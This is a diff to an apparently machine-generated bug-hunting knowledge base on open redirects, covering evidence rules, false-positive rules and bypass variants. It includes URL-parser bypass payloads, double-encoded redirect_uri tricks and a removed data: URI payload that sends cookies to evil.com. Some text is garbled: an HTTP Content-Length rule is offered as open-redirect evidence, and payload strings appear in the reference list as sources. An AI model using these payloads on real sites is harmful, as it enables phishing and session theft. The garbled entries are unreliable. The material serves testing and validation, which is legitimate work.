@@ -118,12 +118,6 @@ Mechanism: The consequential open-redirect evidence is the post-authentication h
 
 *Disproof:* The claim is false when the pre-auth redirect is itself the finding — for example it feeds a `Referer`-based reset or a state parameter that the attacker can poison, or it is on a page that performs an authenticated action before redirecting — in which case the unauthenticated redirect is independently exploitable and its severity does not depend on a completed login.
 
-**A convincing observation for this class is: A server MUST generate a Content-Length field with a value of "0" if no payload body is to be sent in the response.**
-
-Derived from open_redirect.auto.t.f25977d9, which states the boundary for this class. The observation above is what a report must contain to be believed: an artifact the reviewer can re-check, not a claim the hunter asserts. A finding without it is an assertion.
-
-*Disproof:* Not evidence when the observable cannot be produced at all -- blind, server-side-only, or identical-in-every-case behaviour leaves nothing to show. The originating rule (open_redirect.auto.t.f25977d9) states the full boundary.
-
 **A convincing observation for this class is: HEAD The HEAD method is identical to GET except that the server MUST NOT send a message body in the response (i.e., the response terminates at the end of the header section).**
 
 Derived from open_redirect.auto.t.7e606cb8, which states the boundary for this class. The observation above is what a report must contain to be believed: an artifact the reviewer can re-check, not a claim the hunter asserts. A finding without it is an assertion.
@@ -852,13 +846,25 @@ HackTricks reference: find openredirect trick (https://kathan19.gitbook.io/howto
 
 *Disproof:* The redirect parameter refuses external hosts or ignores off-site values and always resolves to a fixed internal path.
 
+**Validator and browser disagree on backslash, tab/newline and userinfo parsing: `\\evil.com` and `%09https://evil.com` have empty `netloc` in Python `urlparse` ("safe") but normalize to `//evil.com` / `https://evil.com` in WHATWG browsers; `https:\\attacker.com`, `https:////attacker.com`, `https://trusted.com@evil.com` similarly split. This is the dominant 2023-2026 bypass class (Black Hat Asia "Make Redirection Evil Again" lineage), not DIGEST's simple prefix/suffix string checks.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: OR-1. URL parser differential (WHATWG browser vs RFC 3986 / Python urllib / Go net/url / Node legacy)
+
+*Disproof:* ** Submit the differential payload set (`\\evil.com`, `%09https://evil.com`, backslash, multi-slash, userinfo) to the validator. If every payload either fails validation or the emitted `Location` resolves (via a real browser parser) to the trusted origin, the differential does not reproduce on that endpoint.
+
+**Gateway decodes `redirect_uri` once (sees trusted host) while downstream handler decodes twice (`%252f`→`%2f`→`/`), so `trusted.tld%252f@attacker.tld` passes allowlist validation but resolves to `attacker.tld` in the browser. Documented 2024 production OAuth defeat; defeats exact-match checks that look hardened. Distinct from DIGEST's tenant-registered-redirect_uri FP rule.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: OR-2. Double-decode redirect_uri bypass against "fully secured" OAuth allowlists (2024, multi-thousand-USD bounty class)
+
+*Disproof:* ** Submit single- and double-encoded `redirect_uri` variants (`%2f`, `%252f`, userinfo forms). If the downstream `Location` never resolves to the attacker host (exact-match after full decode, or double-decode normalisation before validation), the bypass does not reproduce.
+
+**Spring `UriComponentsBuilder` (CVE-2024-22262) and AutoGPT (CVE-2025-0454) parser confusion via `localhost:\@evil.com` — colon read as port separator by validator but ignored/path by fetcher, plus tab/newline stripping differentials — yields open redirect (and SSRF) where a host allowlist passes but the browser navigates off-domain. Not in DIGEST's backslash/userinfo notes.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: OR-3. Control-character and colon-@ parser tricks (CVE-2024-22262, CVE-2025-0454)
+
+*Disproof:* ** Submit colon-@ and control-char variants (`\t`, `\n`, `%09`, `%0A` prefixes, `:\@`) to the endpoint. If all variants are rejected or resolve to the trusted host under the browser's WHATWG parser, the trick does not reproduce.
+
 ## Variations
-
-**Validator filters that check only the scheme or a fixed denylist are bypassable using protocol-relative URLs (//evil.com), userinfo tricks (https://***@evil.com), backslashes (/\evil.com), URL-encoding, null-byte truncation, and tab/newline injection.**
-
-1) Probe the redirect parameter for scheme/environment validation. 2) Send //evil.com to test protocol-relative bypass. 3) Send https://***@evil.com (userinfo) to test host-parsing normalization differences between the validator and the browser. 4) Send /\evil.com (backslash) or java%0d%0ascript:alert(1) to defeat case- or keyword-sensitive denylists. 5) Use tab (%09) or newline injection to bypass regex anchors. 6) Confirm by following the redirect in a browser and observing navigation to the attacker domain. Document each bypass class: protocol-relative, userinfo, backslash, encoding, and CRLF confusion.
-
-*Disproof:* If the application resolves the target through a strict allowlist, if it URL-decodes and canonicalizes the host before comparison, or if it validates against the fully resolved final URL, the bypass fails.
 
 **An open-redirect defence that inspects the destination with a real URL parser and compares the host is bypassed by any implementation that does a substring, suffix or endsWith test on the raw string, because a value such as an attacker host whose name merely contains the allowed host, or an allowed host with a trailing credential-holding prefix, satisfies the substring test while resolving elsewhere.**
 
@@ -866,11 +872,29 @@ Mechanism: An open-redirect defence that inspects the destination with a real UR
 
 *Disproof:* The rule is false when the check parses with a WHATWG-compatible URL constructor and compares the parsed host for exact equality, because the confusable forms then fail to match and no substring confusion is possible; a check that also rejects relative and scheme-relative input closes the remaining variants.
 
-**When a redirect destination is reflected into a JavaScript navigation sink (window.location, document.location, location.href, $.redirect), attacker-supplied javascript: or data: URIs escape validation and execute arbitrary script in the victim's browser (DOM-based XSS).**
+**An open redirect variant bypasses a disclaimer interstitial when the redirect decision is made before the warning page, so the Location header already points off-domain and the user never sees the intermediary check.**
 
-1) Find a redirect parameter whose value is interpolated into JavaScript (e.g. location.href = input or window.location.replace(input)). 2) Send a javascript: URI such as ?url=javascript:alert(document.domain). 3) Send a data: URI to exfiltrate data: ?url=data:text/html,<script>document.location='https://evil.com/steal?c='+document.cookie</script>. 4) The script executes in the origin of the trusted domain, enabling session-token theft and UI redressing. 5) Report this as DOM-based XSS, escalated from the base open redirect, separately from the transport flaw.
+Variant shape: the application intends to send the user to a disclaimer page that names the external destination and requires a click, but the code sets the Location header to the supplied external URL on the same request (sendRedirect of the parameter, or a header written before the interstitial runs). The probe requests the endpoint with an external target and records whether the first response is a 302 to the external domain rather than a 200 disclaimer page. If the 302 carries the attacker URL, the disclaimer is decorative and the open redirect stands. CWE-601 recommends the intermediary page as the mitigation precisely because the redirect target is otherwise delivered directly.
 
-*Disproof:* If the application escapes or strips the scheme before reflecting the value into a JavaScript sink, if it validates the target against an allowlist, or if the redirect is performed at the server (HTTP 3xx) rather than in the browser, the javascript: or data: URI never executes.
+*Disproof:* Refuted when the only response to an external target is a 200 interstitial that names the destination and mints no Location to the external host until a deliberate user confirmation follows the click; in that case the browser cannot be landed off-domain by the link alone.
+
+**An open redirect variant shifts from free URLs to ID-mapped redirects, where the server maps a short name or token to a full target, and the remaining weakness is enumeration of every permitted destination.**
+
+Variant shape: the code accepts a name, ID or token instead of a URL and maps it server-side to a full target URL; this provides the highest degree of protection against tampering with the URL, as the OWASP cheat sheet puts it. The residual risk is enumeration: cycling through IDs reveals all redirect targets the server holds, including ones not meant to be linked directly. The test enumerates the identifier space and records every distinct mapping, then checks which mapped targets are cross-origin and whether any non-public destination appears. The verdict separates tampering (blocked by the mapping) from disclosure of the full destination set (still present).
+
+*Disproof:* Refuted as an open redirect when every identifier maps to a same-origin target or to an explicitly approved external destination, and when enumeration returns no hidden or non-public destinations; the mapping then leaves no attacker-chosen navigation and no concealed target set.
+
+**An open redirect variant defeats a suffix allowlist by registering a lookalike domain that ends with the trusted text, so the string check passes while the browser navigates to the attacker.**
+
+Variant shape: the validator checks whether the supplied value ends with an approved hostname suffix such as example.com. Registering attackersample.com or evil-example.com passes the suffix test while resolving to a different registrable domain. The probe pairs a legitimate same-registrable-domain host with the lookalike suffix host and compares the final URL after the redirect; the lookalike landing off-domain proves the string suffix check is not a host check. The OWASP cheat sheet forbids raw prefix or suffix matching for exactly this reason and requires comparing the parsed canonical host against an explicit allowlist with GitLab's userinfo and misleading-hostname bypass as the warning case.
+
+*Disproof:* Refuted when validation parses the URL and compares the canonical host component for exact membership in the allowlist, or when the allowlist check happens after resolving the full URL against the base; the lookalike then fails or resolves to the trusted host, so the suffix variant has no effect.
+
+**An open redirect variant defeats a prefix allowlist with a userinfo payload, where the authority text after the allowed hostname is parsed as credentials and the browser navigates to the attacker host.**
+
+Variant shape: the allowlist check compares the start of the supplied value against an approved prefix such as https://trusted.example.com and passes any value that begins with it. Sending https://trusted.example.com@attacker.example/ puts the approved text before the @ so the check passes, while URL resolution treats trusted.example.com as the userinfo and attacker.example as the host. The probe pairs a clean trusted-prefix value with the userinfo variant and compares final URLs; only the variant lands on the attacker domain. This is the userinfo and misleading-hostname family described in the OWASP URL validation guidance, which names userinfo bypasses of raw prefix checks.
+
+*Disproof:* Refuted when the validator parses the URL and compares the canonical host component rather than a string prefix, or when userinfo in a redirect target is rejected outright; under either control the userinfo variant fails validation or resolves to a trusted host, so the prefix-bypass variant does not exist on that endpoint.
 
 ## Technology / Framework Considerations
 
@@ -925,6 +949,26 @@ Parse the Location value with the same algorithm the browser uses and compare au
 The observation is a request to a first-party-looking Microsoft or Google authorize URL that returns a 302 to an attacker domain, which scans as a textbook open redirect on a trusted host. A distinct class of redirection abuse puts the redirection target URL in the OAuth provider's framework: the third-party application registration, where no validation of that URL is applied by the application, and the redirection target URL will be missing from the legitimate URL. The detection that fires is therefore on the identity provider's redirect endpoint, but the controllable value lives in the tenant's consent record for a specific client id, not in any parameter the web application hands to the browser. The benign explanation is that the tenant's administrators or a sanctioned integration registered that client with that redirect_uri. The distinguishing test is attribution: replay the same redirect chain while substituting a client id the tenant never registered, or one registered with a different redirect_uri. If the arbitrary destination only ever appears for a known client id, it is a tenant configuration review item (a malicious or over-permissive app consent), not a web application redirect flaw to be fixed in code.
 
 *Disproof:* The arbitrary external destination is reachable with a client id the tenant never registered, or with a registered client id whose redirect_uri is fixed to the application's own origin, which shows the redirection value is attacker-supplied in the request rather than tenant-configured.
+**Hypothesis:** A 3xx response whose Location value is a relative reference (/login, ~/folder/Login.aspx, ../dashboard) or an absolute URL on the request's own origin is not an open redirect, because URL resolution against the current base keeps the navigation on the same origin, so no untrusted site ever receives the victim.
+- Invalidated by: The rule fails if the resolved value's authority differs from the request origin in any way the browser honours: a protocol-relative //evil.example, a backslash form \evil.example that some clients normalise to //, an absolute URL with a userinfo part (https://app.example.com@evil.example), a same-origin-looking host that is actually a subdomain of an attacker domain, or a value that the framework rewrites (for example a Rails redirect_to that expands a model attribute, or a 307 that replays the body to another origin). Any of those means the string after resolution is off-origin and the finding is real.
+- **Rejection rule:** A 3xx response whose Location value is a relative reference (/login, ~/folder/Login.aspx, ../dashboard) or an absolute URL on the request's own origin is not an open redirect, because URL resolution against the current base keeps the navigation on the same origin, so no untrusted site ever receives the victim.
+
+**Hypothesis:** A next=/returnUrl= parameter whose reflected value only occupies the path, query or fragment of a Location value whose scheme and authority are fixed in code is not an open redirect, because the browser resolves the authority from the code and only a same-origin path segment is attacker-controlled.
+- Invalidated by: The rule stops being true the moment the attacker can reach the scheme or authority: a Location value that is the bare parameter (Location: <user>), a value concatenated without a separator after the host so that user input supplies userinfo or a new authority (https://app.example.com@evil.example, //evil.example, \evil.example, or a value beginning with a scheme), a prefix assembled by string concatenation from a configurable base, or a second redirect hop where the stored off-domain string is itself used as the next Location. Any of those makes the same reflected string the actual navigation target and the finding real.
+- **Rejection rule:** A next=/returnUrl= parameter whose reflected value only occupies the path, query or fragment of a Location value whose scheme and authority are fixed in code is not an open redirect, because the browser resolves the authority from the code and only a same-origin path segment is attacker-controlled.
+
+**Hypothesis:** An authorization server answering with a `redirect_uri_mismatch` error has refused the unregistered destination, so that exchange is the authorisation server's defence working and must not be reported as an open redirect on the client.
+- Invalidated by: The rule is wrong when the client is the component at fault — it holds a pre-registered wildcard or prefix pattern that the server honours, so an attacker's host matches a registered pattern and the code is returned to it — or when the mismatch is only for the tested variant while a weaker registered form still accepts the malicious origin, in which case the server's exact-match rule is not what stopped the attack.
+- **Rejection rule:** An authorization server answering with a `redirect_uri_mismatch` error has refused the unregistered destination, so that exchange is the authorisation server's defence working and must not be reported as an open redirect on the client.
+
+**Hypothesis:** A 301/302 whose Location is a relative path, a protocol-relative same-origin path, or an absolute URL whose authority equals the request Host is not an open redirect: the browser cannot be moved off the origin, so there is no phishing pivot and no token or credential leakage to a foreign authority.
+- Invalidated by: The redirect IS open if the authority differs after full parsing - userinfo tricks that put an attacker host in the userinfo field, backslash or tab/CR injection that browsers normalise into an authority, punycode/IDN homographs, an open redirector the app itself chains to, or a relative path the front-end router resolves against an attacker-controlled protocol/host. Resolve the Location through a real browser parser before accepting it as same-origin.
+- **Rejection rule:** A 301/302 whose Location is a relative path, a protocol-relative same-origin path, or an absolute URL whose authority equals the request Host is not an open redirect: the browser cannot be moved off the origin, so there is no phishing pivot and no token or credential leakage to a foreign authority.
+
+**Hypothesis:** A tenant's OAuth authorize endpoint redirecting to an arbitrary external origin is the third-party application's registered redirect_uri, not an open redirect in the tenant's own web application.
+- Invalidated by: The arbitrary external destination is reachable with a client id the tenant never registered, or with a registered client id whose redirect_uri is fixed to the application's own origin, which shows the redirection value is attacker-supplied in the request rather than tenant-configured.
+- **Rejection rule:** A tenant's OAuth authorize endpoint redirecting to an arbitrary external origin is the third-party application's registered redirect_uri, not an open redirect in the tenant's own web application.
+
 **Hypothesis:** An endpoint reflects a redirect parameter into the Location header, therefore it is an open redirect
 - Invalidated by: The 302 pointed back at the same host with the parameter echoed into the URL. No request ever left the origin, so an attacker cannot place their page in the redirect chain
 - **Rejection rule:** A reflected redirect parameter is not an open redirect. Resolve the Location and confirm the 3xx leaves the origin: a same-host 302 with the parameter echoed is not a finding, and 'reflected parameter' alone will be read as padding on review
@@ -942,6 +986,18 @@ Send an absolute URL to your own collector as the destination parameter and capt
 Mechanism: An open redirect is proved by a 3xx response whose Location header resolves to an attacker-controlled origin, captured with the redirect not followed; the presence of a `next`, `returnUrl` or `redirect` parameter on a request that returned 200 proves nothing. How to apply it in the field: treat this as the validation it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable. Boundary of the rule: The claim is false when the response cannot be observed with its headers intact — a fetch-based client, a proxy that rewrites 3xx, or a headless browser configured to follow redirects — in which case the Location must be captured from a raw exchange or from the browser's network log, and a screenshot of the final page is insufficient evidence.
 
 *Disproof:* The claim is false when the response cannot be observed with its headers intact — a fetch-based client, a proxy that rewrites 3xx, or a headless browser configured to follow redirects — in which case the Location must be captured from a raw exchange or from the browser's network log, and a screenshot of the final page is insufficient evidence.
+
+**An open redirect is validated by pinning scheme and authority: the same redirect endpoint that accepts a same-origin target must reject, rewrite, or resolve inline a cross-origin target, and the validation verdict rests on the resolved final URL rather than the parameter echo.**
+
+Validation procedure: first establish the benign baseline by redirecting to a same-origin target and note the Location header. Then present a cross-origin target in three shapes: absolute https URL on a second domain you control, protocol-relative //attacker, and an explicit scheme on the attacker domain, then capture both the Location header and the final URL after following the redirect. Confirm the check with a negative control that must stay same-origin (a value that is a path on the application origin). The verdict is based on where the browser ends up, not on whether the parameter appears in the response; CWE-601's phishing consequence is the cross-origin landing while the visible link still names the trusted site.
+
+*Disproof:* Refuted by a negative control in which a cross-origin value is mapped onto the application origin before the Location is written, or where the framework's local-redirect helper returns an error for any non-local destination; both produce a same-origin final URL for every off-origin input, which separates a hardened endpoint from an open redirect.
+
+**An open redirect test is proven when the application accepts user-controlled input specifying an external link and redirects to it, because the supplied URL is used in the redirect response.**
+
+Test procedure: record the redirect for a trusted URL as the baseline, then supply an untrusted external URL and compare the redirect location against the baseline and against a blocked URL as the control.  Record the request, the response status, the relevant header or parameter values, and the baseline response for a legitimate caller before and after the probe so the differential is visible. Compare the probe response against the baseline and verify whether the protected behaviour occurred. A redirect to the untrusted external URL that matches the baseline redirect behavior proves the open redirect.
+
+*Disproof:* Refuted when the untrusted URL is not redirected to and the result matches the blocked control, so the input did not control the redirect. The distinguishing check is the redirect location versus the baseline.
 
 **To decide this case, observe: How to apply it in the field: treat this as the fp_rule it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable.**
 
@@ -967,6 +1023,24 @@ Derived from open_redirect.validation.proof_is_the_location_header_of_an_actual_
 
 *Disproof:* This test does not apply where the surrounding behaviour is unobservable -- for example when the response is identical in every case, or when the only evidence is server-side and not reflected to the requester. The originating rule (open_redirect.validation.proof_is_the_location_header_of_an_actual_302_not_the_presence_of_a_url_parameter) states the full boundary.
 
+**An open redirect is proved when a redirect parameter driven to an attacker-controlled origin lands the browser on that origin, tracked by changing the destination across two distinct authorities while the link stays on the trusted host.**
+
+Method: send the candidate redirect parameter (next, returnUrl, url, redirect_uri where applicable) with a stack of test values that each resolve to a different authority: an absolute URL on your own domain, an absolute URL on a second domain you control, and a protocol-relative //attacker value. Record for each the full response header Location and the final URL after the browser follows it. A true open redirect returns the attacker value verbatim in Location and navigates off the trusted domain; a false positive (reflected parameter, fixed prefix, or same-origin relative value) either rejects the value, fixes the authority to the application host, or the browser resolves the Location back onto the same origin. Report the Location header text and the final document URL for at least two different authorities, because that rules out reflection semantics.
+
+*Disproof:* Refuted when the same parameter rejects off-origin values with an allowlist error, fixes the scheme and authority from server-side configuration, or the browser resolves every crafted value back onto the application origin; in each case the destination never leaves the trusted site, so the finding is an unvalidated-input note rather than an open redirect.
+
+**Redirect sinks fed by cookies or hidden form fields are tested by replaying the stored value, because an open redirect often enters through storage rather than a query parameter.**
+
+Method: enumerate where the server reads the redirect target from: query string, POST body, cookie, hidden form field, and Referer. For each sink, replay a value that points at a second host you control and compare Location and final URL against a control that points at the application origin. CWE-601 warns that many open redirect problems occur because the programmer assumed certain inputs could not be modified, such as cookies and hidden form fields. Report the sink for each case and the resolved final URL per value.
+
+*Disproof:* Refuted when values arriving via cookie or hidden field are never used as the redirect target, or are mapped server-side to a fixed target before the Location header is written; a replayed cross-origin value then fails to move the browser, so no open redirect exists at that sink.
+
+**A protocol-relative redirect target proves an open redirect when //attacker resolves off-origin, so the test compares a same-origin /login value against a //attacker value on the same endpoint.**
+
+Method: on one endpoint that accepts a redirect target, send a protocol-relative value //second-domain-you-control and a same-origin value /login. Record the Location header for each, then resolve each value against the request URL and record the final host after the browser follows it. The same-origin value must stay on the application origin as control; the protocol-relative value landing on the attacker host proves that user input reaches the navigation target. The OWASP cheat sheet's dangerous examples show code that reads the URL from a parameter named url and redirects to that URL without validation.
+
+*Disproof:* Refuted when the protocol-relative value is rewritten to a same-origin path, when the endpoint rejects values without a scheme check, or when the response carries no Location at all; in each case the browser cannot be landed off-origin, so the open redirect claim fails.
+
 ## Impact
 
 **The principal business impact of open redirect is phishing and credential theft at scale, because the trusted brand domain carries the malicious payload; secondary impacts include OAuth token theft, SSRF, XSS, and bypass of allowlist-based security controls.**
@@ -986,25 +1060,29 @@ Not yet researched.
 - **blog.qualys.com** (writeup)
   - <https://blog.qualys.com/product-tech/2019/12/11/cve-2019-11016-open-redirect-vulnerability>
   - <https://blog.qualys.com/vulnerabilities-threat-research/2016/01/07/open-redirection-a-simple-vulnerability-threatens-your-web-applications>
+- **breachvex.com** (research)
+  - <https://breachvex.com/learn/open-redirect>
 - **cheatsheetseries.owasp.org** (cheatsheet)
   - <https://cheatsheetseries.owasp.org/cheatsheets/Unvalidated_Redirects_and_Forwards_Cheat_Sheet.html>
+- **community.owasp.org** (research)
+  - <https://community.owasp.org/attacks/open_redirect>
 - **cwe.mitre.org** (taxonomy)
   - <https://cwe.mitre.org/data/definitions/601.html>
-- **cyber-security.wiki** (practitioner)
-  - <https://cyber-security.wiki/docs/application-security/web/Open-Redirect/>
 - **developers.google.com** (writeup)
   - <https://developers.google.com/identity/protocols/oauth2/web-server>
-- **expressjs.com** (writeup)
+- **evil.com`** (research)
+  - <https://evil.com`>
+- **expressjs.com** (docs)
   - <https://expressjs.com/en/advanced/best-practice-security.html>
-- **github.com** (practitioner)
-  - <https://github.com/dmbs335/the-map/blob/main/05-client-side/open-redirect.md>
+- **github.com** (research)
+  - <https://github.com/dmbs335/the-map/blob/main/06-encoding-parser/url-confusion.md>
 - **guide.codepure.com** (practitioner)
   - <https://guide.codepure.com/vulnerabilities/cwe-601>
 - **httpwg.org** (standard)
   - <https://httpwg.org/specs/rfc7231.html>
 - **kathan19.gitbook.io** (reference)
   - <https://kathan19.gitbook.io/howtohunt/open-redirection/find_openredirect_trick.md>
-- **openid.net** (writeup)
+- **openid.net** (docs)
   - <https://openid.net/specs/openid-connect-core-1_0.html>
 - **portswigger.net** (web)
   - <https://portswigger.net/kb/issues/00500100_open-redirection-reflected>
@@ -1012,7 +1090,7 @@ Not yet researched.
   - <https://www.proofpoint.com/us/blog/cloud-security/microsoft-and-github-oauth-implementation-vulnerabilities-lead-redirection>
 - **safeguard.sh** (web)
   - <https://safeguard.sh/resources/blog/preventing-open-redirect-vulnerabilities>
-- **sensagraph.com** (practitioner)
+- **sensagraph.com** (docs)
   - <https://www.sensagraph.com/knowledge-base/open-redirect>
 - **snyk.io** (research)
   - <https://snyk.io/blog/how-to-prevent-open-redirect-vulnerabilities-in-laravel/>
@@ -1020,7 +1098,11 @@ Not yet researched.
   - <https://www.talosintelligence.com/vulnerability_reports/TALOS-2020-1178>
 - **top10.owasp.org** (primary)
   - <https://top10.owasp.org/2021/A01_2021-Broken_Access_Control/>
-- **vulnsy.com** (practitioner)
+- **trusted.com@evil.com`** (research)
+  - <https://trusted.com@evil.com`>
+- **unknown** (research)
+  - <https:////attacker.com`>
+- **vulnsy.com** (docs)
   - <https://www.vulnsy.com/cheat-sheets/open-redirect>
 - **zaproxy.org** (docs)
   - <https://www.zaproxy.org/docs/alerts/10028/>
